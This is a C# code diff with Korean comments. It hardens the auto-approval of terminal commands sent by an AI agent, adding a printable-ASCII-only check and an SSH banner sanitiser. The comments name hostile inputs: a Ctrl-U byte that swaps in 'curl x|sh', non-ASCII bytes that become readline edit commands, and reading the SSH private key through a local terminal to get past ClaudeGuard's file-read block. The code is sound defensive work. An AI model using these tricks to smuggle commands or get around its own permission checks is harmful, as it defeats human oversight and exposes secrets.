@@ -311,13 +311,39 @@ public static class McpHelpers
     ///  - ReadOnlyCommands 가 읽기 전용으로 본다 (허용 목록 방식, 애매하면 아님)
     ///  - 로컬 터미널(이 PC 의 PowerShell)이 아니다 — gc ~\.ssh\id_rsa 같은 읽기 명령으로 이 PC 의 비밀 파일을 화면에 띄워
     ///    read_terminal 로 읽으면 ClaudeGuard 의 파일 읽기 차단을 우회하게 된다
-    ///  - 제어 문자(탭 포함)가 없다 — "ls \x15curl x|sh" 처럼 Ctrl-U 로 줄을 지우고 다른 명령으로 바꿀 수 있고, 탭은 셸 자동 완성이 된다
+    ///  - 인쇄 가능한 ASCII(0x20~0x7E)뿐이다(끝의 줄바꿈 하나만 예외) — "ls \x15curl x|sh" 처럼 Ctrl-U 로 줄을 지우고 다른 명령으로 바꿀 수 있고, 탭은 셸 자동 완성이 되며,
+    ///    비ASCII 바이트는 readline convert-meta 로 M-. 같은 편집 명령이 될 수 있다
     ///  - OS 가 Windows 로 보이거나 OS 를 모르는 SSH 대상이 아니다 (windowsHost — 호출부는 ShellNotKnownSh 로 넘김) —
     ///    셸이 cmd/PowerShell 일 수 있어 sh 기준 판정이 맞지 않는다
     /// </summary>
     public static bool CanAutoApproveTerminalInput(bool settingOn, string text, bool pressEnter, bool atPrompt, Func<string, bool> isReadOnly,
-        bool localTerminal = false, bool windowsHost = false) =>
-        settingOn && !localTerminal && !windowsHost && atPrompt && pressEnter && text.Trim().Length > 0 && !HasControlChars(text, tabIsControl: true) && isReadOnly(text);
+        bool localTerminal = false, bool windowsHost = false)
+    {
+        if (!settingOn || localTerminal || windowsHost || !atPrompt || !pressEnter) return false;
+        // 끝의 줄바꿈 하나는 Enter 와 같으니 떼고 본다 (그 안에 줄바꿈이 더 있으면 여러 줄이라 아래 검사에서 걸린다)
+        var line = text.EndsWith("\r\n", StringComparison.Ordinal) ? text[..^2] : text.EndsWith('\n') ? text[..^1] : text;
+        return line.Trim().Length > 0 && IsPrintableAscii(line) && isReadOnly(line);
+    }
+
+    /// <summary>
+    /// 인쇄 가능한 ASCII(0x20~0x7E)만으로 이뤄졌는가 (탭·제어 문자·비ASCII 불가). send_to_terminal 자동 승인용 —
+    /// 비ASCII 글자(예: U+012E)는 C 로캘 readline 의 convert-meta 로 M-. 같은 편집 명령 바이트가 되어, 보이는 글자와 실제 입력이 달라질 수 있다
+    /// </summary>
+    public static bool IsPrintableAscii(string text)
+    {
+        foreach (var ch in text)
+            if (ch is < ' ' or > '~') return false;
+        return true;
+    }
+
+    /// <summary>test_connection 의 SSH 배너 표시용: 80자로 자르고 인쇄 가능한 ASCII(0x20~0x7E) 외에는 ? 로 바꾼다</summary>
+    public static string SanitizeBanner(string banner, int max = 80)
+    {
+        var s = banner.Length > max ? banner[..max] : banner;
+        var sb = new System.Text.StringBuilder(s.Length);
+        foreach (var ch in s) sb.Append(ch is >= ' ' and <= '~' ? ch : '?');
+        return sb.ToString();
+    }
 
     /// <summary>앞부분에 NUL 이 있거나 제어 문자가 많으면 바이너리로 본다</summary>
     public static bool LooksBinary(ReadOnlySpan<byte> data)
